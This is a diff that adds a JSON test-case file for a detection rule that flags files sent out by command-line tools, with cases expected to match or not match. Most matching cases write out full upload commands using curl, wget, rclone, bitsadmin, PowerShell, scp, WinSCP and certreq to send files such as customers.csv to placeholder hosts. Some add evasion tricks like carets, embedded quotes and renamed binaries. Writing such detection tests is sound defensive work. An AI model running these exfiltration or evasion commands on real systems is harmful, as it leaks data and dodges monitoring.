@@ -1,0 +1,240 @@
+{
+  "rule": "rule.data_sent_from_command_line",
+  "description": "A file sent by curl, rclone, bitsadmin, BITS, pscp, scp, WinSCP, tftp, certreq or PowerShell matches; a download by the same tools, a request with no file, an npm scope and an unknown line do not.",
+  "cases": [
+    {
+      "name": "curl uploads a file in a form -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl -F \"file=@C:\\Reports\\customers.csv\" https://files.example/upload"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "device form: curl -T to a server -> match",
+      "event": {
+        "Image": "\\Device\\HarddiskVolume3\\Windows\\System32\\curl.exe",
+        "ParentImage": "\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl.exe -s -u bob:<redacted> -T C:\\Reports\\customers.csv ftp://198.51.100.20/in/"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "tricks: two blanks, a caret, quotes inside the words and a long dash -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "c^url  -s \u2014T  C:\\Reports\\\"customers\".csv  \"https://files.example/in/\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "curl in a form, a relative file and any field's name -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "curl.exe -X POST -F x=@customers.csv http://198.51.100.20:8080/"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a renamed curl with its long switch -> match",
+      "event": {
+        "Image": "C:\\ProgramData\\Example\\c.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "C:\\ProgramData\\Example\\c.exe --silent --upload-file D:\\db.bak https://files.example/in/"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "wget posts a file -> match",
+      "event": {
+        "Image": "C:\\Tools\\wget.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "wget --quiet --post-file=C:\\Reports\\customers.csv https://files.example/in"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "PowerShell's curl, which is Invoke-WebRequest -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"curl https://files.example/in -Method Put -InFile C:\\Reports\\customers.csv\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "rclone copies to a cloud store -> match",
+      "event": {
+        "Image": "C:\\Tools\\rclone.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "rclone.exe copy D:\\Data remote:in --max-age 90d"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a renamed rclone, by its own switches -> match",
+      "event": {
+        "Image": "C:\\ProgramData\\Example\\svc.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "svc.exe copy D:\\Data box:in --transfers 12 --config C:\\ProgramData\\Example\\r.conf"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "bitsadmin uploads -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "bitsadmin /transfer example /upload /priority normal https://files.example/in/db.bak D:\\db.bak"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "Start-BitsTransfer uploads -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "powershell -c \"Start-BitsTransfer -Source D:\\db.bak -Destination https://files.example/in/db.bak -TransferType Upload\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "pscp, the local path first, the password hidden -> match",
+      "event": {
+        "Image": "C:\\Program Files\\PuTTY\\pscp.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "pscp -batch -pw <redacted> C:\\Reports\\customers.csv bob@files.example:/in"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "Windows' own scp, the local folder first -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\OpenSSH\\scp.exe",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "scp -r D:\\Reports bob@files.example:/in"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "WinSCP with a put -> match",
+      "event": {
+        "Image": "C:\\Program Files (x86)\\WinSCP\\WinSCP.com",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "winscp.com /command \"open sftp://bob:<redacted>@files.example/\" \"put C:\\Reports\\*.csv /in/\" exit"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "certreq posts a file -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\certreq.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "certreq -Post -config https://files.example/ C:\\Reports\\customers.csv"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "Invoke-WebRequest with a file -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"iwr https://files.example/in -Method Put -InFile C:\\Reports\\customers.csv\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "Invoke-RestMethod with a body read from a file -> match",
+      "event": {
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "pwsh -c \"Invoke-RestMethod -Uri https://files.example/in -Method Post -Body (Get-Content C:\\Reports\\customers.csv -Raw)\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "WebClient's UploadFile -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"(New-Object Net.WebClient).UploadFile('https://files.example/in','C:\\Reports\\customers.csv')\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "near miss: curl brings a file from the same address -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "curl -L -o C:\\Reports\\customers.csv https://files.example/upload"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: curl sends a text that is in the line -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "curl.exe -s -f -X POST -H \"Content-Type: application/json\" -d \"{\\\"status\\\":\\\"ok\\\"}\" https://api.example/v1/ping"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: scp brings a log from a server -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\OpenSSH\\scp.exe",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "scp ana@web01.example:/var/log/example.log C:\\Logs"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: WinSCP brings files from a server -> no match",
+      "event": {
+        "Image": "C:\\Program Files (x86)\\WinSCP\\WinSCP.com",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "winscp.com /command \"open sftp://ana@files.example/\" \"get /out/*.csv C:\\Reports\\\" exit"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a BITS download from a folder called uploads -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"Start-BitsTransfer -Source https://www.example/uploads/manual.pdf -Destination C:\\Docs\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: npm with a scope -> no match",
+      "event": {
+        "Image": "C:\\Program Files\\nodejs\\node.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "\"C:\\Program Files\\nodejs\\node.exe\" npm-cli.js login --scope=@example --registry=https://npm.example"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: robocopy copies between folders -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\Robocopy.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "robocopy C:\\Reports D:\\Backup\\Reports /MIR"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "line not known: curl with no line -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\curl.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": null
+      },
+      "expected_match": false
+    }
+  ]
+}
